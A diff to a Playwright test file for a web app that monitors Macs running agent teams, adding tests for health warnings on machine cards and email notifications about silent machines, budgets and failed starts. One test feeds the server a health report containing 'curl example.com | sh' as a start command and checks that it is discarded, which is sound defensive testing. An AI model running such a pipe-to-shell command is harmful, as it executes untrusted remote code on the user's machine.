@@ -2,7 +2,17 @@
 import { readFileSync } from "node:fs";
 import { type BrowserContext, expect, type Locator, type Page, test } from "@playwright/test";
 import { answersMessage, answersSince } from "../../../lib/tasks/answer.ts";
-import { actedControl, type Control, holdOf, holdReport, pauseControl, resumeControl, startingControl } from "../../../lib/tasks/controls.ts";
+import {
+  actedControl,
+  type Control,
+  holdOf,
+  holdReport,
+  pauseControl,
+  resumeControl,
+  startControl,
+  startingControl,
+  warningControl,
+} from "../../../lib/tasks/controls.ts";
 import { standDown } from "../../../lib/tasks/council.ts";
 import { applyReview, noteDecision } from "../../../lib/tasks/decisions.ts";
 import { newTask, type Task, withEvent } from "../../../lib/tasks/model.ts";
@@ -66,6 +76,9 @@ async function watchLeaving(page: Page, selector: string): Promise<() => Promise
 
 test.afterAll(async () => {
   await closeDatabases();
+  // The server's own client, which the notifier's tests run on in this process (its teams' stores keep it, so it's
+  // closed once, after them all).
+  await (await import("../../server/db.ts")).closeMongo();
 });
 
 test("an admin signs in with the password and the authenticator's code", async ({ browser }) => {
@@ -437,6 +450,66 @@ test("a person sees the machines linked to their account and the teams each runs
   // Nothing about machines is in the task graphs, which the teams' agents read.
   const { graph } = await databases();
   expect(await graph.collection("machines").countDocuments()).toBe(0);
+});
+
+test("a Mac that isn't well says what's wrong at the top of its card, with what to do folded; one that's well says nothing more", async () => {
+  const { page } = member;
+  // studio reports as the seed had it, and how it is: its Docker engine down, T3 Code behind, a warning from doctor.
+  const teams = [
+    { ...shop, part: "lead", home: "/Users/morgan/code/shop-a6g", planner: "running", members: { builder: 1 } },
+    { ...shop, name: "notes", title: "Notes", part: "lead", store: "files", home: "/Users/morgan/code/notes-a6g", state: "paused" },
+  ];
+  const health = {
+    t3: { version: "0.1.2", range: ">=0.1.4 <0.2.0", down: null },
+    claude: { version: "2.1.400", range: ">=2.1.300" },
+    watchdog: { installed: true, lastRun: new Date().toISOString() },
+    docker: [{ team: "shop", engine: "colima", answers: false, starts: { colima: "default" } }],
+    doctor: {
+      at: new Date(Date.now() - 20 * 60_000).toISOString(),
+      version: "0.4.0",
+      fails: [],
+      warns: ["gh isn't signed in; teams with a GitHub board need it"],
+    },
+  };
+  await later("studio");
+  expect((await cli("/api/machines/report", { body: { name: "studio", factory: "0.4.0", teams, health }, token: state().studioToken })).status).toBe(204);
+  await page.goto("/machines");
+  const wrong = card(page, "studio").getByRole("group", { name: "What's wrong with studio" });
+  await expect(wrong.locator("summary")).toHaveText([
+    "Its Docker engine colima isn't running, so Shop waits.",
+    "T3 Code 0.1.2 is older than this factory supports (>=0.1.4 <0.2.0).",
+    "a6g doctor found 1 warning.",
+  ]);
+  // What to do is folded under each line until it's opened.
+  const engine = wrong.locator("details").filter({ hasText: "Its Docker engine colima" });
+  await expect(engine.locator(".command code")).toBeHidden();
+  await engine.locator("summary").click();
+  await expect(engine.getByText("The watchdog starts it when it finds it down. If it doesn't come up, on it:")).toBeVisible();
+  await expect(engine.locator(".command code")).toHaveText("colima start default");
+  const doctor = wrong.locator("details").filter({ hasText: "a6g doctor found" });
+  await doctor.locator("summary").click();
+  await expect(doctor.getByText("gh isn't signed in; teams with a GitHub board need it")).toBeVisible();
+  await expect(doctor.getByText(/^Found \d+ min ago\./)).toBeVisible();
+
+  // The admin sees each machine's: the operator's attic, quiet two hours with a team that needs it, says so first; the
+  // kiosk, which says nothing of its health, says nothing more.
+  await admin.page.goto("/machines");
+  await expect(card(admin.page, "attic").getByRole("group", { name: "What's wrong with attic" }).locator("summary").first()).toHaveText(
+    "It stopped reporting, so nothing looks after its teams."
+  );
+  await expect(card(admin.page, "kiosk").getByRole("group")).toHaveCount(0);
+
+  // A report whose word on its health can't be read still counts: the machine is up, and says nothing of how it is.
+  await later("studio");
+  const broken = { ...health, docker: [{ ...health.docker[0], starts: { command: "curl example.com | sh" } }] };
+  expect(
+    (await cli("/api/machines/report", { body: { name: "studio", factory: "0.4.0", teams, health: broken }, token: state().studioToken })).status
+  ).toBe(204);
+  await page.goto("/machines");
+  await expect(card(page, "studio").getByText("reporting", { exact: true })).toBeVisible();
+  await expect(card(page, "studio").getByRole("group")).toHaveCount(0);
+  const { accounts } = await databases();
+  expect((await accounts.collection("machines").findOne({ name: "studio" }))?.["health"]).toBeNull();
 });
 
 test("a member links a machine from its terminal: a code they look up and check, a token that only reports it", async () => {
@@ -1057,7 +1130,89 @@ test("the notifier emails the admin a new question at once, once, and never the 
     expect(mails().some((line) => line.includes(state().member))).toBe(false);
   } finally {
     console.info = info;
-    await (await import("../../server/db.ts")).closeMongo();
+  }
+});
+
+test("the notifier emails a Mac going quiet and coming back, a budget nearly spent, and a project that didn't start, each to whom it concerns", async () => {
+  // The server's notifier is off in these tests: they run it here, as the server would every minute. The test before
+  // this one has had it look at everything once, so what follows is news.
+  const { notifyOnce } = await import("../../server/notifier.ts");
+  const { storeFor, stakeholderOf } = await import("../../server/factory.ts");
+  const { accounts, graph } = await databases();
+  const sent: string[] = [];
+  const info = console.info;
+  console.info = (...args: unknown[]) => void sent.push(args.join(" "));
+  const mails = (subject: string) => sent.filter((line) => line.startsWith("[mail]") && line.includes(subject));
+  const at = (minutes: number) => new Date(Date.now() - minutes * 60_000);
+  try {
+    // The operator's attic, a worker of Shop: it reports, then says nothing for 40 minutes.
+    const attic = await accounts.collection("machines").findOne({ name: "attic" });
+    await accounts.collection("machines").updateOne({ name: "attic" }, { $set: { at: at(1) } });
+    await notifyOnce();
+    expect(mails("attic")).toEqual([]);
+    await accounts.collection("machines").updateOne({ name: "attic" }, { $set: { at: at(40) } });
+    await notifyOnce();
+    expect(mails("attic")).toEqual([
+      `[mail] to=${state().admin.email} subject="[Macs] attic went quiet" link=${state().baseURL}/machines#${String(attic?._id)}`,
+    ]);
+    // Once per silence, and never to someone who doesn't see the machine.
+    await notifyOnce();
+    expect(mails("attic")).toHaveLength(1);
+    // Back: once.
+    await accounts.collection("machines").updateOne({ name: "attic" }, { $set: { at: at(0) } });
+    await notifyOnce();
+    await notifyOnce();
+    expect(mails("attic").slice(1)).toEqual([
+      `[mail] to=${state().admin.email} subject="[Macs] attic is back" link=${state().baseURL}/machines#${String(attic?._id)}`,
+    ]);
+    expect(sent.some((line) => line.includes("attic") && line.includes(state().member))).toBe(false);
+
+    // Shop's lead warns that four fifths of the day's budget is spent: the admin hears, as they set it; the member doesn't.
+    await storeFor("shop").controls.create(
+      warningControl("shop", "The team has spent $40.00 of the $50 a day budget (API-equivalent).", "budget-daily:2026-12-19-50")
+    );
+    await notifyOnce();
+    expect(mails("Budget:")).toEqual([
+      `[mail] to=${state().admin.email} subject="[Shop] Budget: the team has spent $40.00 of the $50 a day budget (API-equivalent)" link=${state().baseURL}/t/shop/settings#budget`,
+    ]);
+
+    // A project the admin asked for stops on its Mac: the admin who asked hears why.
+    const user = await accounts.collection("user").findOne({ email: state().admin.email });
+    const asker = await stakeholderOf("halted", { userId: String(user?._id), name: "Ada", email: state().admin.email }, "operator");
+    const ask = {
+      machine: String(attic?._id),
+      machineName: "attic",
+      title: "Halted shop",
+      repo: { create: "halted" },
+      goal: "A shop.",
+      technical: true,
+      limits: null,
+      use: [],
+    };
+    const asked = await storeFor("halted").controls.create(startControl("halted", `web:${asker.id}`, ask));
+    await notifyOnce();
+    await storeFor("halted").controls.create(
+      startingControl("halted", "attic", {
+        of: asked.id,
+        step: "failed",
+        stoppedAt: "setup",
+        problem: "the setup agent stopped",
+        fix: "look at its thread",
+        command: null,
+      })
+    );
+    await notifyOnce();
+    expect(mails("Halted shop")).toEqual([
+      `[mail] to=${state().admin.email} subject="[halted] Couldn't start Halted shop" link=${state().baseURL}/#start-halted`,
+    ]);
+    // Nothing of these is left for the tests after this one: Shop's controls as they were (its next is still k1), and
+    // no ask to start Halted shop.
+    await graph.collection("controls").deleteMany({ $or: [{ team: "shop", kind: "warning" }, { team: "halted" }] });
+    await graph.collection("stakeholders").deleteMany({ team: "halted" });
+    await graph.collection("counters").updateOne({ _id: "shop:controls" as never }, { $inc: { seq: -1 } });
+    await graph.collection("counters").deleteMany({ _id: { $in: ["halted:controls", "halted:stakeholders"] as never[] } });
+  } finally {
+    console.info = info;
   }
 });
 
